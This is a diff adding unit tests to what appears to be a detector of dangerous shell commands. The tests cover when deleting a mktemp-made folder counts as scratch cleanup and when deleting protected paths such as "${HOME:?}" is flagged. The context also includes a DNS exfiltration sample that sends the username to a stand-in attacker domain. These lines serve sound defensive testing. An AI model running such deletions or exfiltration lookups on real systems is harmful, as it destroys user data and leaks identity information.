@@ -34,6 +34,18 @@ test('a mktemp name that leaves its own folder is still a protected-path delete'
   assert.deepEqual([...scratchRootVars('x="$(mktemp -d)/../.."\n')], []);
 });
 
+test('a folder variable that starts empty and is then made by mktemp is still scratch, but only by its own name', () => {
+  const opened = 'UI_TMP=""\nui_open() {\n  UI_TMP="$(mktemp -d)"\n}\nui_close() {\n  if [[ -n "$UI_TMP" ]]; then\n    ';
+  assert.equal(loud(opened + RM + ' "$UI_TMP"\n  fi\n}\n', PROTECTED), false);
+  assert.equal(loud(opened + RM + ' "$UI_TMP/etc"\n  fi\n}\n', PROTECTED), true, 'an empty value turns the child path into an absolute one');
+  assert.equal(loud('X=""\n' + RM + ' "$X"\n', PROTECTED), true, 'never set to a scratch folder at all');
+});
+
+test('a ${VAR:?} guard is read as the variable it guards', () => {
+  assert.equal(loud('export TMP="$BATS_TMPDIR"/ruby-build-test\nteardown() {\n  ' + RM + ' "${TMP:?}"\n}\n', PROTECTED), false);
+  for (const text of [RM + ' "${HOME:?}"\n', RM + ' "${TARGET:?no target}"\n', RM + ' "${HOME:?}/"\n']) assert.equal(loud(text, PROTECTED), true, text);
+});
+
 test('a DNS lookup with a substituted label is exfiltration, a table cell naming a host is not', () => {
   for (const text of [
     'nslookup $(whoami).x7k2.attacker-dns.example.com\n',
